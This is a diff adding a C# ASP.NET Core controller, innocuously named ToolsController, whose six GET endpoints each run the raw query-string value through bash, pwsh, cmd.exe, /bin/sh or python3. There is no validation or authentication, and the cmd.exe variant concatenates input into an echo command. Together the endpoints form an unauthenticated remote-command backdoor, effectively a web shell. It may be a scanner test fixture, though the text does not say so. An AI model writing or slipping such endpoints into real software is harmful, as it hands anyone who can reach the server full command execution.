@@ -1,0 +1,60 @@
+using System.Diagnostics;
+using Microsoft.AspNetCore.Mvc;
+
+public class ToolsController : ControllerBase
+{
+    [HttpGet("/t1")]
+    public IActionResult T1(string q)
+    {
+        var psi = new ProcessStartInfo("bash");
+        psi.ArgumentList.Add("-c");
+        psi.ArgumentList.Add(q);
+        Process.Start(psi);
+        return Ok();
+    }
+
+    [HttpGet("/t2")]
+    public IActionResult T2(string q)
+    {
+        var psi = new ProcessStartInfo { FileName = "pwsh" };
+        psi.ArgumentList.Add("-Command");
+        psi.ArgumentList.Add(q);
+        Process.Start(psi);
+        return Ok();
+    }
+
+    [HttpGet("/t3")]
+    public IActionResult T3(string q)
+    {
+        var psi = new ProcessStartInfo { FileName = "cmd.exe" };
+        psi.ArgumentList.Add("/c");
+        psi.ArgumentList.Add("echo " + q);
+        Process.Start(psi);
+        return Ok();
+    }
+
+    [HttpGet("/t4")]
+    public IActionResult T4(string q)
+    {
+        var psi = new ProcessStartInfo();
+        psi.ArgumentList.Add("-c");
+        psi.ArgumentList.Add(q);
+        psi.FileName = "/bin/sh";
+        Process.Start(psi);
+        return Ok();
+    }
+
+    [HttpGet("/t5")]
+    public IActionResult T5(string q)
+    {
+        Process.Start("bash", new[] { "-c", q });
+        return Ok();
+    }
+
+    [HttpGet("/t6")]
+    public IActionResult T6(string q)
+    {
+        Process.Start("python3", new List<string> { "-c", q });
+        return Ok();
+    }
+}
